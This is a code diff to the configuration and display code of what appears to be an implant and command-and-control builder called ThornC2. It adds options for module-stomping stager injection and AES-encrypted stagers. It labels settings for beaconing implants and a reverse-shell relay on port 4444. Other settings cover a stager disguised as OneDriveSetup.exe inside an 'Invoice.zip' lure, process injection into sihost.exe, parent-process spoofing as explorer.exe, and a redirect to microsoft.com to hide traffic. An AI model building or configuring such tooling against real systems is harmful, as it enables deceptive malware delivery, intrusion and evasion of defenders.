@@ -49,6 +49,11 @@ DEFAULT_CONFIG = {
     # Stager injection
     "stager_inject_target": r"C:\Windows\System32\sihost.exe",
     "stager_ppid_proc":     "explorer.exe",
+    "component_stager_inject": "module_stomp",
+    "component_stager_crypto": "aes_256_cbc",
+    # Build location — "server" (default, POSTs to /api/build) or "local"
+    # (runs cargo in-process on this machine; requires Rust toolchain).
+    "build_location":       "server",
 }
 
 # ── Persistence ───────────────────────────────────────────────────────────────────
@@ -103,21 +108,22 @@ def show_config(cfg: dict):
     section("Current Configuration")
     station = _station_base(cfg)
     fields = [
-        ("Station",      station,                        "base URL for all payloads"),
+        ("Station",      station,                        "Base Station URL for all payloads"),
         ("Key",          cfg["key"],                     f"{len(cfg['key'])} / 32 bytes"),
         ("IV",           cfg["iv"],                      f"{len(cfg['iv'])} / 16 bytes"),
-        ("Implant ID",   cfg["imp_id"],                  ""),
-        ("Implant URL",  cfg["url"],                     "implant beacons here (station)"),
-        ("C2 URL",       cfg.get("c2_url", cfg["url"]), "station calls back here (ThornC2)"),
+        ("Implant ID",   cfg["imp_id"],                  "Unique Implant name per engagement"),
+        ("Implant URL",  cfg["url"],                     "Implant beacons here (Station)"),
+        ("C2 URL",       cfg.get("c2_url", cfg["url"]), "Station calls back here (ThornC2)"),
         ("Relay Port",   str(cfg.get("relay_port", 4444)), "TCP relay for reverse shells"),
-        ("Cover Redirect", cfg.get("cover_redirect", "https://www.microsoft.com"), "non-beacon traffic redirect"),
-        ("Stager File",  cfg.get("stager_filename", "OneDriveSetup.exe"), "filename served from station"),
-        ("Stager URL",   cfg.get("stager_url", ""),      "derived: station/backdoors/stagers/<filename>"),
-        ("Implant File", cfg.get("implant_filename", "ActivityReport"), "implant output filename"),
-        ("ZIP Filename",    cfg.get("zip_filename",         "Invoice.zip"),                          "output ZIP file"),
-        ("ZIP Stager",      cfg.get("zip_stager_name",      "OneDriveSetup.exe"),                    "stager name inside the ZIP"),
-        ("Inject Target",   cfg.get("stager_inject_target", r"C:\Windows\System32\sihost.exe"),      "process spawned for injection"),
-        ("PPID Spoof",      cfg.get("stager_ppid_proc",     "explorer.exe"),                         "process to spoof as parent"),
+        ("Cover Redirect", cfg.get("cover_redirect", "https://www.microsoft.com"), "Non-beacon traffic redirect"),
+        ("Stager File",  cfg.get("stager_filename", "OneDriveSetup.exe"), "Stager filename output"),
+        ("Stager URL",   cfg.get("stager_url", ""),      "Derived: station/backdoors/stagers/<filename>"),
+        ("Implant File", cfg.get("implant_filename", "ActivityReport"), "Implant filename output"),
+        ("ZIP Filename",    cfg.get("zip_filename",         "Invoice.zip"),                          "ZIP filename output"),
+        ("ZIP Stager",      cfg.get("zip_stager_name",      "OneDriveSetup.exe"),                    "Stager filename inside ZIP"),
+        ("Inject Target",   cfg.get("stager_inject_target", r"C:\Windows\System32\sihost.exe"),      "Process spawned for injection"),
+        ("PPID Spoof",      cfg.get("stager_ppid_proc",     "explorer.exe"),                         "Process to spoof as parent"),
+        ("Build Location", cfg.get("build_location", "server"), "Location to build rust"),
     ]
     for name, val, note in fields:
         note_str = f"  {grey(note)}" if note else ""
